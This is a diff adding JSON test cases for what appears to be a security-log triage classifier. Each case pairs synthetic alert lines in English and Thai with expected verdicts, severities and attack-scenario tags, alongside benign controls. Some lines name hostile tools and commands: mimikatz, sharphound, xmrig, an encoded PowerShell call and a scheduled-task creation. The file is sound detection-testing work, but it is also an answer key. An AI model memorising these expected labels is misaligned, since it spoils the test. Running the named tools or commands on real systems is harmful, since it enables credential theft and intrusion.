+      }
+    },
+    {
+      "id": "b3-chain-cloud",
+      "log": [
+        "2026-12-24 10:00:00 CloudTrail exposed api key used user=ci-bot2 src=198.51.100.73",
+        "2026-12-24 10:01:00 CloudTrail eventName=AttachUserPolicy policy=AdministratorAccess user=ci-bot2",
+        "2026-12-24 10:02:00 CloudTrail eventName=StopLogging user=ci-bot2",
+        "2026-12-24 10:03:00 CloudTrail bucket hr-files now public-read user=ci-bot2"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "defense-disabled",
+          "token-theft",
+          "cloud-exposure",
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-insider",
+      "log": [
+        "2026-12-24 10:00:00 PC-34 teamviewer unapproved install user=ton",
+        "2026-12-24 10:01:00 PC-34 usb malware scan alert user=ton",
+        "2026-12-24 10:02:00 DLP bulk download 9000 files user=ton"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "malware",
+          "remote-tool",
+          "usb-threat",
+          "insider-collection"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-container",
+      "log": [
+        "2026-12-24 10:00:00 K8S-N3 malicious npm package ran in container api",
+        "2026-12-24 10:01:00 K8S-N3 docker.sock mounted in container api",
+        "2026-12-24 10:02:00 K8S-N3 xmrig process started"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "cryptomining",
+          "container-escape",
+          "supply-chain"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-vishing",
+      "log": [
+        "2026-12-24 10:00:00 HELPDESK user=mint helpdesk impersonation reported",
+        "2026-12-24 10:01:00 PC-35 rmm not approved installed user=mint",
+        "2026-12-24 10:02:00 PC-35 process hollowing detected user=mint",
+        "2026-12-24 10:03:00 PC-35 pass-the-hash suspected user=mint"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "lateral-movement",
+          "process-injection",
+          "remote-tool",
+          "voice-phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-notchain-different-users",
+      "log": [
+        "2026-12-24 10:00:00 PC-41 mail phishing reported user=a1",
+        "2026-12-24 10:01:00 PC-42 uac bypass detected user=b2",
+        "2026-12-24 10:02:00 PC-43 schtasks /create /tn backup user=c3"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "persistence",
+          "privilege-escalation",
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-notchain-all-blocked",
+      "log": [
+        "2026-12-24 10:00:00 PC-44 phishing link user=ek action=blocked",
+        "2026-12-24 10:01:00 PC-44 powershell.exe -enc AAAA user=ek action=blocked",
+        "2026-12-24 10:02:00 PC-44 mimikatz user=ek action=blocked"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "credential-dump",
+          "powershell",
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-notchain-authorised",
+      "log": [
+        "2026-12-24 10:00:00 PC-45 sharphound.exe user=rt1",
+        "2026-12-24 10:01:00 PC-45 uac bypass detected user=rt1",
+        "2026-12-24 10:02:00 PC-45 pass-the-hash suspected user=rt1",
+        "Note: authorized penetration test approved by CISO"
+      ],
+      "expect": {
+        "verdict": "BTP",
+        "severity": "Low",
+        "scenarios": [
+          "lateral-movement",
+          "ad-recon",
+          "privilege-escalation"
+        ]
+      }
+    },
+    {
+      "id": "c4-inhibit-recovery-1",
+      "log": [
+        "2026-12-24 10:00:00 SRV-BK1 all restore points were wiped by user=ops9"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "inhibit-recovery"
+        ]
+      }
+    },
+    {
+      "id": "c4-inhibit-recovery-2",
+      "log": [
+        "2026-12-24 10:00:00 NAS2 snapshots erased from console session"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "inhibit-recovery"
+        ]
+      }
+    },
+    {
+      "id": "c4-defense-disabled-3",
+      "log": [
+        "2026-12-24 10:00:00 PC-51 endpoint protection was switched off by local user"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "defense-disabled"
+        ]
+      }
+    },
+    {
+      "id": "c4-defense-disabled-4",
+      "log": [
+        "2026-12-24 10:00:00 SRV-A audit logging turned off on file server"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "defense-disabled"
+        ]
+      }
+    },
+    {
+      "id": "c4-log-cleared-5",
+      "log": [
+        "2026-12-24 10:00:00 SRV-B someone removed the security log on this server"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "log-cleared"
+        ]
+      }
+    },
+    {
+      "id": "c4-ransomware-6",
+      "log": [
+        "2026-12-24 10:00:00 FS03 thousands of documents made unreadable within minutes"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ransomware"
+        ]
+      }
+    },
+    {
+      "id": "c4-exfiltration-7",
+      "log": [
+        "2026-12-24 10:00:00 PROXY 40 GB transferred to personal cloud by user=ae"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "exfiltration"
+        ]
+      }
+    },
+    {
+      "id": "c4-new-admin-8",
+      "log": [
+        "2026-12-24 10:00:00 IAM user temp77 was given full control of the subscription"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "c4-brute-force-9",
+      "log": [
+        "2026-12-24 10:00:00 SRV-C hundreds of wrong password entries for one user"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "brute-force"
+        ]
+      }
+    },
+    {
+      "id": "c4-password-spray-10",
+      "log": [
+        "2026-12-24 10:00:00 IDP incorrect password tried on many accounts from one address"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": [
+          "password-spray"
+        ]
+      }
+    },
+    {
+      "id": "c4-impossible-travel-11",
+      "log": [
+        "2026-12-24 10:00:00 IDP user=ae signed in from two countries in 20 minutes"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "impossible-travel"
+        ]
+      }
+    },
+    {
+      "id": "c4-mfa-fatigue-12",
+      "log": [
+        "2026-12-24 10:00:00 IDP dozens of push notifications to user=ae at 3am"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "mfa-fatigue"
+        ]
+      }
+    },
+    {
+      "id": "c4-phishing-13",
+      "log": [
+        "2026-12-24 10:00:00 MAIL message impersonating the bank reached 12 inboxes"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "c4-credential-dump-14",
+      "log": [
+        "2026-12-24 10:00:00 PC-52 unknown tool harvested browser passwords"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "credential-dump"
+        ]
+      }
+    },
+    {
+      "id": "c4-lateral-movement-15",
+      "log": [
+        "2026-12-24 10:00:00 PC-52 remotely launched a command on several servers"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "lateral-movement"
+        ]
+      }
+    },
+    {
+      "id": "c4-persistence-16",
+      "log": [
+        "2026-12-24 10:00:00 PC-52 program in temp folder set to start at every reboot via scheduled task"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "persistence"
+        ]
+      }
+    },
+    {
+      "id": "c4-web-shell-17",
+      "log": [
+        "2026-12-24 10:00:00 WEB9 apache launched a command prompt"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "web-shell"
+        ]
+      }
+    },
+    {
+      "id": "c4-malware-18",
+      "log": [
+        "2026-12-24 10:00:00 PC-53 excel spawned a command line window"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "malware"
+        ]
+      }
+    },
+    {
+      "id": "c4-c2-19",
+      "log": [
+        "2026-12-24 10:00:00 PC-53 keeps contacting a newly registered domain"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "c2"
+        ]
+      }
+    },
+    {
+      "id": "c4-dns-tunnel-20",
+      "log": [
+        "2026-12-24 10:00:00 PC-53 sends dns lookups with unusually long names"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "dns-tunnel"
+        ]
+      }
+    },
+    {
+      "id": "c4-port-scan-21",
+      "log": [
+        "2026-12-24 10:00:00 PC-54 probed 300 ports on multiple hosts"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "port-scan"
+        ]
+      }
+    },
+    {
+      "id": "c4-payment-fraud-22",
+      "log": [
+        "2026-12-24 10:00:00 MAIL supplier asks to use a different bank account"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "payment-fraud"
+        ]
+      }
+    },
+    {
+      "id": "c4-data-destruction-23",
+      "log": [
+        "2026-12-24 10:00:00 CLOUD dozens of virtual machines were destroyed by user=x1"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "data-destruction"
+        ]
+      }
+    },
+    {
+      "id": "c4-token-theft-24",
+      "log": [
+        "2026-12-24 10:00:00 GIT access keys found in a public repository"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "token-theft"
+        ]
+      }
+    },
+    {
+      "id": "c4-mail-forwarding-25",
+      "log": [
+        "2026-12-24 10:00:00 M365 mailbox rule sends all mail to an external address"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "mail-forwarding"
+        ]
+      }
+    },
+    {
+      "id": "c4-privilege-escalation-26",
+      "log": [
+        "2026-12-24 10:00:00 SRV-D guest account obtained root access"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "privilege-escalation"
+        ]
+      }
+    },
+    {
+      "id": "c4-cloud-exposure-27",
+      "log": [
+        "2026-12-24 10:00:00 CLOUD storage container is open to anyone"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "cloud-exposure"
+        ]
+      }
+    },
+    {
+      "id": "c4-insider-collection-28",
+      "log": [
+        "2026-12-24 10:00:00 DLP user=q exported customer list, thousands of rows"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "insider-collection"
+        ]
+      }
+    },
+    {
+      "id": "c4-inhibit-recovery-29",
+      "log": [
+        "2026-12-24 10:00:00 SRV-BK2 ข้อมูลสำรองถูกลบทั้งหมด"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "inhibit-recovery"
+        ]
+      }
+    },
+    {
+      "id": "c4-defense-disabled-30",
+      "log": [
+        "2026-12-24 10:00:00 PC-55 แอนติไวรัสถูกปิดโดยผู้ใช้"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "defense-disabled"
+        ]
+      }
+    },
+    {
+      "id": "c4-exfiltration-31",
+      "log": [
+        "2026-12-24 10:00:00 PROXY อัปโหลดไฟล์จำนวนมากไปคลาวด์ส่วนตัว"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "exfiltration"
+        ]
+      }
+    },
+    {
+      "id": "c4-new-admin-32",
+      "log": [
+        "2026-12-24 10:00:00 AD บัญชี temp5 ถูกเพิ่มเข้ากลุ่มผู้ดูแล"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "c4-password-spray-33",
+      "log": [
+        "2026-12-24 10:00:00 VPN รหัสผ่านผิดหลายบัญชีจากที่เดียว"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "password-spray"
+        ]
+      }
+    },
+    {
+      "id": "c4-ransomware-34",
+      "log": [
+        "2026-12-24 10:00:00 FS04 ไฟล์จำนวนมากเปิดไม่ได้และชื่อเปลี่ยน"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ransomware"
+        ]
+      }
+    },
+    {
+      "id": "c4-phishing-35",
+      "log": [
+        "2026-12-24 10:00:00 MAIL อีเมลแอบอ้างเป็นธนาคาร"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "c4-payment-fraud-36",
+      "log": [
+        "2026-12-24 10:00:00 MAIL คู่ค้าขอเปลี่ยนเลขบัญชี"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "payment-fraud"
+        ]
+      }
+    },
+    {
+      "id": "c4-inhibit-recovery-37",
+      "log": [
+        "2026-12-24 10:00:00 VEEAM job history shows recovery points deleted one after another by svc_old"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "inhibit-recovery"
+        ]
+      }
+    },
+    {
+      "id": "c4-defense-disabled-38",
+      "log": [
+        "2026-12-24 10:00:00 PC-61 the EDR service was killed ten minutes after login"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "defense-disabled"
+        ]
+      }
+    },
+    {
+      "id": "c4-log-cleared-39",
+      "log": [
+        "2026-12-24 10:00:00 SRV-F event logs erased, gap of 3 hours"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "log-cleared"
+        ]
+      }
+    },
+    {
+      "id": "c4-ransomware-40",
+      "log": [
+        "2026-12-24 10:00:00 FS07 hundreds of files encrypted by one process"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "ransomware"
+        ]
+      }
+    },
+    {
+      "id": "c4-exfiltration-41",
+      "log": [
+        "2026-12-24 10:00:00 CASB bulk upload to external file sharing site user=lk"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "exfiltration"
+        ]
+      }
+    },
+    {
+      "id": "c4-new-admin-42",
+      "log": [
+        "2026-12-24 10:00:00 AAD contractor account promoted to global administrator"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "c4-brute-force-43",
+      "log": [
+        "2026-12-24 10:00:00 RDP repeated logon failures for user=lk"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "brute-force"
+        ]
+      }
+    },
+    {
+      "id": "c4-impossible-travel-44",
+      "log": [
+        "2026-12-24 10:00:00 SSO login for lk seen from another continent an hour later"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "impossible-travel"
+        ]
+      }
+    },
+    {
+      "id": "c4-credential-dump-45",
+      "log": [
+        "2026-12-24 10:00:00 PC-62 password hashes copied out of the sam database"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "credential-dump"
+        ]
+      }
+    },
+    {
+      "id": "c4-lateral-movement-46",
+      "log": [
+        "2026-12-24 10:00:00 PC-62 tool installed over smb on many machines"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "lateral-movement"
+        ]
+      }
+    },
+    {
+      "id": "c4-persistence-47",
+      "log": [
+        "2026-12-24 10:00:00 PC-63 unknown program added to run key"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "persistence"
+        ]
+      }
+    },
+    {
+      "id": "c4-web-shell-48",
+      "log": [
+        "2026-12-24 10:00:00 SRV-W1 tomcat spawned bash"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "web-shell"
+        ]
+      }
+    },
+    {
+      "id": "c4-malware-49",
+      "log": [
+        "2026-12-24 10:00:00 PC-63 a macro launched powershell"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "malware"
+        ]
+      }
+    },
+    {
+      "id": "c4-c2-50",
+      "log": [
+        "2026-12-24 10:00:00 PC-63 outbound connection to a known bad host on a threat feed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "c2"
+        ]
+      }
+    },
+    {
+      "id": "c4-data-destruction-51",
+      "log": [
+        "2026-12-24 10:00:00 SQL2 someone wiped multiple tables"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "data-destruction"
+        ]
+      }
+    },
+    {
+      "id": "c4-token-theft-52",
+      "log": [
+        "2026-12-24 10:00:00 SaaS stolen session cookies used from new device"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "token-theft"
+        ]
+      }
+    },
+    {
+      "id": "c4-cloud-exposure-53",
+      "log": [
+        "2026-12-24 10:00:00 GCP bucket readable by everyone"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "cloud-exposure"
+        ]
+      }
+    },
+    {
+      "id": "c4-insider-collection-54",
+      "log": [
+        "2026-12-24 10:00:00 GIT user=lk copied source code of dozens of projects, confidential"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "insider-collection"
+        ]
+      }
+    },
+    {
+      "id": "c4-payment-fraud-55",
+      "log": [
+        "2026-12-24 10:00:00 FIN executive emailed asking to change the payee"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "payment-fraud"
+        ]
+      }
+    },
+    {
+      "id": "c4-mfa-fatigue-56",
+      "log": [
+        "2026-12-24 10:00:00 SSO user=lk got many approval requests in a row"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "mfa-fatigue"
+        ]
+      }
+    },
+    {
+      "id": "c4-normal-57",
+      "log": [
+        "2026-12-24 10:00:00 SRV-BK1 old backups deleted by retention job"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-58",
+      "log": [
+        "2026-12-24 10:00:00 NAS2 snapshot created and verified"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-59",
+      "log": [
+        "2026-12-24 10:00:00 PC-51 defender signatures updated"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-60",
+      "log": [
+        "2026-12-24 10:00:00 SRV-A event log service started"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-61",
+      "log": [
+        "2026-12-24 10:00:00 SRV-B log files rotated and old ones removed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-62",
+      "log": [
+        "2026-12-24 10:00:00 FS03 disk encrypted with bitlocker per policy"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-63",
+      "log": [
+        "2026-12-24 10:00:00 PROXY user=ae uploaded slides to external partner portal"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-64",
+      "log": [
+        "2026-12-24 10:00:00 IAM reviewer read access added for auditors"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-65",
+      "log": [
+        "2026-12-24 10:00:00 SRV-C user mistyped password once then logged in"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-66",
+      "log": [
+        "2026-12-24 10:00:00 IDP password expiry reminder sent to all users"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-67",
+      "log": [
+        "2026-12-24 10:00:00 IDP user=ae signed in from the office"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-68",
+      "log": [
+        "2026-12-24 10:00:00 IDP user=ae enrolled a new authenticator"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-69",
+      "log": [
+        "2026-12-24 10:00:00 MAIL newsletter about spotting fake emails sent"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-70",
+      "log": [
+        "2026-12-24 10:00:00 PC-52 password manager installed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-71",
+      "log": [
+        "2026-12-24 10:00:00 PC-52 remote support session closed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-72",
+      "log": [
+        "2026-12-24 10:00:00 PC-52 printer driver loads at startup"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-73",
+      "log": [
+        "2026-12-24 10:00:00 WEB9 nginx reloaded configuration"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-74",
+      "log": [
+        "2026-12-24 10:00:00 PC-53 excel opened budget file"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-75",
+      "log": [
+        "2026-12-24 10:00:00 PC-53 connected to update server"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-76",
+      "log": [
+        "2026-12-24 10:00:00 PC-53 dns server changed to 10.1.0.2"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-77",
+      "log": [
+        "2026-12-24 10:00:00 NET inventory tool scanned office subnet as scheduled"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-78",
+      "log": [
+        "2026-12-24 10:00:00 FIN supplier invoice paid"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-79",
+      "log": [
+        "2026-12-24 10:00:00 CLOUD test virtual machine deleted by owner"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-80",
+      "log": [
+        "2026-12-24 10:00:00 GIT api key rotated"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-81",
+      "log": [
+        "2026-12-24 10:00:00 M365 inbox rule moves newsletters to a folder"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-82",
+      "log": [
+        "2026-12-24 10:00:00 SRV-D sudo package upgraded"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-83",
+      "log": [
+        "2026-12-24 10:00:00 CLOUD storage container private"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-84",
+      "log": [
+        "2026-12-24 10:00:00 DLP user=q downloaded one report"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-85",
+      "log": [
+        "2026-12-24 10:00:00 SRV-BK2 สำรองข้อมูลสำเร็จ"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-86",
+      "log": [
+        "2026-12-24 10:00:00 PC-55 แอนติไวรัสอัปเดตแล้ว"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-87",
+      "log": [
+        "2026-12-24 10:00:00 PROXY อัปโหลดรูปโปรไฟล์"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-88",
+      "log": [
+        "2026-12-24 10:00:00 AD สร้างบัญชีพนักงานใหม่"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-89",
+      "log": [
+        "2026-12-24 10:00:00 VPN ผู้ใช้เข้าสู่ระบบสำเร็จ"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-90",
+      "log": [
+        "2026-12-24 10:00:00 FS04 ย้ายไฟล์ไปโฟลเดอร์ใหม่"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-91",
+      "log": [
+        "2026-12-24 10:00:00 HR อบรมเรื่องอีเมลหลอกลวง"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-92",
+      "log": [
+        "2026-12-24 10:00:00 FIN ตรวจเลขบัญชีคู่ค้าแล้วถูกต้อง"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-93",
+      "log": [
+        "2026-12-24 10:00:00 VEEAM recovery point created"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-94",
+      "log": [
+        "2026-12-24 10:00:00 PC-61 EDR service restarted"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-95",
+      "log": [
+        "2026-12-24 10:00:00 SRV-F event log size increased"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-96",
+      "log": [
+        "2026-12-24 10:00:00 FS07 user opened encrypted zip with password"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-97",
+      "log": [
+        "2026-12-24 10:00:00 CASB file shared with customer at external company"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-98",
+      "log": [
+        "2026-12-24 10:00:00 AAD user added to marketing group"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-99",
+      "log": [
+        "2026-12-24 10:00:00 RDP session disconnected"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "c4-normal-100",
+      "log": [
+        "2026-12-24 10:00:00 SSO login from Bangkok"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
